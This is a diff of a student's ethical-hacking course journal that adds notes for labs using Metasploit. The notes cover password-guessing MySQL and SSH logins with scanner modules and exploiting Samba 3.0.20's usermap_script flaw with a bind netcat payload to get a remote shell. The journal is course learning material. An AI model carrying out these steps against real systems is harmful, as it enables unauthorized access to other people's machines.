@@ -7,7 +7,12 @@
  - [Module 3 - Vulnerability Assessment](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal#module-3---vulnerability-assessment)
    - [Lab 3-1 : NMAP Script Engine](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal#lab-3-1--nmap-script-engine)
    - [Lab 3-2 : Nessus Class Activity 1](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal#lab-3-2-nessus-class-activity)
-
+ - [Module 4 - Password Guessing](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal#module-4---password-guessing)
+   - [Lab 4-1 : Password Guessing](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal#lab-4-1--password-guessing)
+ - [Module 5 - Exploit Frameworks](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal/_edit#module-5---exploit-frameworks)
+   - [Introduction to Metasploit](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal/_edit#introduction-to-metasploit-with-msfconsole-commands-assignment-4-1)
+   - [Lab 5-1 : Metasploit with MySQL](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal/_edit#lab-5-1--metasploit-with-mysql)
+   - [Lab 5-2 : Metasploit with Samba](https://github.com/alex-cart/Tech-Journal-Home-Page/wiki/SEC-335-Ethical-Hacking-Tech-Journal/_edit#lab-5-2--metasploit-with-samba)
 
 # Module 1 - Passive Recon
 ## Assignment 1-2 : Passive Recon Tools
@@ -281,5 +286,37 @@ dns-blacklist:
    - `hosts` = lists all host in the database. Will show IP address, MAC, name, OS Name, purpose, info, and comments
    - `services [IP ADDR]` = opens service information for host stored in DB. If you ran `-sV` or `-A` against the system initially, the "info" column will show service information and versions
    - `[OPTION] -c col1, col2` = to shorten the output of a table (such as hosts, services, etc.) by specifying columns
+ + Common location for modules:
+   - `/usr/share/metasploit-framework/modules/...` `/exploits...` or `/auxiliary`
 ## Lab 5-1 : Metasploit with MySQL
- + In this lab, we explored the capabilities of Metasploit to start exploiting vulnerable MySQL login privileges
+ + In this lab, we explored the capabilities of Metasploit to start exploiting vulnerable MySQL and SSH login privileges.
+ + MySQL Steps:
+   - Run `db_nmap` scan with `-sV` `-A` options to get information about the target. See MySQL running on 3306
+   - `msf5> search mysql` = searches modules for mysql vulnerabilities... we will look at `10 auxiliarly/scanner/mysql/mysql_login ... normal ... No ... MySQL Login Utility`
+      - With the name of a module, you are able to "use it" -- auxiliary modules do not require a payload but allow more than exploitation, such as scanning, fuzzing, and sniffing.
+      - `use auxiliarly/scanner/mysql/mysql_login`
+   - `msf5 auxiliarly(scanner/mysql/mysql_login) > info` or `options` = shows information about this module, including, when executed, the target IP/host (RHOSTS), target port (RPORTS), etc. as necessary. Info also shows acknowledgements and references, including its CVE
+      - MySQL_Login Module should set `RHOSTS` `RPORT` `USERNAME` (default: root) `set USER_AS_PASS true` (and use `unset` to unset something)
+   - `msf5 auxiliarly(scanner/mysql/mysql_login) > exploit` = to execute ... you should now be able to see the password if it worked! 
+      - connect to MySQL db using `mysql -u root -p password -h 192.168.ip.addr`
+ + SSH Steps:
+   - `use auxiliarly/scanner/ssh/ssh_login` module
+   - set `options` and `exploit`
+   - You can now view `sessions` to see active sessions
+   - To use a session listed, use the command: `sessions -i [SESSION_NUMBER]`
+
+## Lab 5-2 : Metasploit with Samba 
+ + In this lab, we exploited a common Samba vulnerability by pushing arbitrary code execution attack into an environmental field in order to gain netcat access to the target system
+ + Find a SMB exploit
+   - Since we are running an actual exploit, we will need to specify a **payload**
+   - Run the `db_nmap` scan with versions, find ports used by Samba (139, 445). Alternatively, you can also search for module to find the version of Samba :
+      - `search smb type:auxiliary` >>> `use auxiliary/scanner/smb/smb_version` ... get the version (3.0.20)
+   - Search Google for exploit on 3.0.20 version of samba.... rapid7 and offensive-security have good resources
+      - If you really want to be cool, you can run the commands:
+         - `searchsploit samba 3.0.20` to search for known exploits/vulns with keywords "samba" and "3.0.20". Then, look at the "Path" column and get the path of the exploit
+         - `cat /usr/share/exploitdb/exploits/[PATH] | grep CVE | sed -e 's/^[ \t]*//'`, such as where [PATH] is `/unix/remore/16320.rb`. This will give you the CVE of the associated exploit
+   - Follow the instruction in the CVE page (`use exploit/multi/samba/usermap_script`)
+      - View payloads with `show payloads`
+      - `set PAYLOAD cmd/unix/bind_netcat` to set the payload, set the hosts, then exploit
+   - You now have an open session of netcat on remote system :)
+   - This is similar to ShellShock exploit, where we can pass arbitrary code into a header field of a SMB query; this code gets executed and opens netcat listener on target system. Very bad.
